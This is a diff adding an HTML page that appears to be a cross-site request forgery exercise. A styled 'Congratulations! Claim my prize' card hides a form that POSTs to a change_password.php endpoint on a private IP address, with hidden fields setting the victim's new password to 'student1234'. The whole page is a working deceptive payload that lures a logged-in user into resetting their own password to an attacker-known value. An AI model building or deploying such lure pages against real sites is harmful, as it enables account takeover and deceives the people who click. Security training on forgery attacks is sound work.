@@ -1,0 +1,136 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Claim Your Prize!</title>
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            overflow: hidden;
+        }
+
+        .card {
+            width: 90%;
+            max-width: 430px;
+            padding: 45px 35px;
+            text-align: center;
+            background: white;
+            border-radius: 24px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.25);
+            animation: appear 0.7s ease;
+        }
+
+        .prize-icon {
+            font-size: 75px;
+            margin-bottom: 20px;
+            animation: bounce 2s infinite;
+        }
+
+        h1 {
+            color: #292d45;
+            font-size: 30px;
+            margin-bottom: 15px;
+        }
+
+        p {
+            color: #777;
+            font-size: 16px;
+            line-height: 1.6;
+            margin-bottom: 30px;
+        }
+
+        button {
+            width: 100%;
+            padding: 17px;
+            border: none;
+            border-radius: 12px;
+            background: linear-gradient(135deg, #ffb347, #ff6b35);
+            color: white;
+            font-size: 19px;
+            font-weight: bold;
+            letter-spacing: 1px;
+            cursor: pointer;
+            box-shadow: 0 8px 20px rgba(255, 107, 53, 0.35);
+            transition: all 0.3s ease;
+        }
+
+        button:hover {
+            transform: translateY(-4px);
+            box-shadow: 0 12px 25px rgba(255, 107, 53, 0.5);
+        }
+
+        button:active {
+            transform: scale(0.97);
+        }
+
+        .footer {
+            margin-top: 22px;
+            font-size: 12px;
+            color: #aaa;
+        }
+
+        @keyframes appear {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="card">
+        <div class="prize-icon">🎁</div>
+
+        <h1>Congratulations!</h1>
+
+        <p>
+            You've been selected for an exclusive prize!
+            Click below to continue and discover your reward.
+        </p>
+
+        <form action="http://10.4.71.1:8081/change_password.php"
+              method="POST">
+
+            <input type="hidden" name="new_password"
+                   value="student1234">
+
+            <input type="hidden" name="confirm_password"
+                   value="student1234">
+
+            <button type="submit">
+                CLAIM MY PRIZE
+            </button>
+        </form>
+
+        <div class="footer">
+            Thank you for participating!
+        </div>
+    </div>
+
+</body>
+</html>
